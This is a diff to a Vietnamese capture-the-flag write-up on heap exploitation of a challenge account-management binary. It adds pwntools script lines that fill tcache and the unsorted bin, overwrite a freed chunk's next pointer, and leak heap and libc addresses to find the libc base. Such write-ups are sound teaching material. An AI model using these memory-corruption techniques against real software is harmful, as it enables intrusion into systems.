@@ -85,7 +85,7 @@ Ghi đè `rating` và nối chuỗi leak Heap:
     p.sendlineafter(b'choice:',b'5')
     p.recvuntil(b'A'*8)
     heap_leak=u64(p.recv(6)+b'\x00\x00')
-    main_arena=heap_leak+0x360
+    
 
 ## Leak libc
 Với một số bins bins (small, large, unsorted), con trỏ của chunk cuối sẽ trỏ về `main_arena`. Mà `main_arena` nằm trong phân vùng libc.
@@ -101,10 +101,50 @@ Khi free 7 chunk đầu thì chúng sẽ được đưa vào tcache bins. Và t�
 Để leak được `main_arena` thì cần:
 
 - Free 8 chunk để đưa vào Usorted bins.
-- Đưa địa chỉ chunk chứa `main_arena` vào *next của 1 chunk khác.
+- Đưa địa chỉ chunk chứa `main_arena` vào *next.
 - login_user()
 - show_account_info()
 
+- Script:
 
+        main_arena=heap_leak+0x360
+
+Tạo thêm 7 chunk (thêm 2 chunk đầu) để có 9 chunk. Chunk cuối để ghi đè *next và chặn top chunk collison
+
+        for i in range(7):    
+        	p.sendlineafter(b'choice:',b'1')
+        	p.sendlineafter(b'username:',f'{i+2}'.encode())
+        	p.sendlineafter(b'password:',b'1')
+        	p.sendlineafter(b'number:',b'1')
+        	p.sendlineafter(b'balance:',b'1')
+        	p.sendlineafter(b'(MB):',b'1')
+        	p.sendlineafter(b'minutes:',b'1')
+        
+        for i in range(8):
+        	p.sendlineafter(b'choice:',b'2')
+        	p.sendlineafter(b'username:',f'{i}'.encode())
+        	p.sendlineafter(b'password:',b'1')
+        
+        	p.sendlineafter(b'choice:',b'7')
+        
+        p.sendlineafter(b'choice:',b'2')
+        p.sendlineafter(b'username:',b'8')
+        p.sendlineafter(b'password:',b'1')
+        
+        payload=b'A'*8
+        payload+=p64(main_arena-0x78)
+        p.sendlineafter(b'choice:',b'3')
+        p.sendlineafter(b'(MB) to use:',b'0')
+        p.sendlineafter(b'minutes to use:',b'0')
+        p.sendafter(b'(1-5):',payload)
+        
+        p.sendlineafter(b'choice:',b'2')
+        p.sendafter(b'username:',b'\x00')
+        p.sendafter(b'password:',b'\x00')
+        
+        p.sendlineafter(b'choice:',b'5')
+        p.recvuntil(b'Rating: ')
+        libc_leak=u64(p.recv(6)+b'\x00\x00')
+        libc.address=libc_leak-0x21ace0
 
 
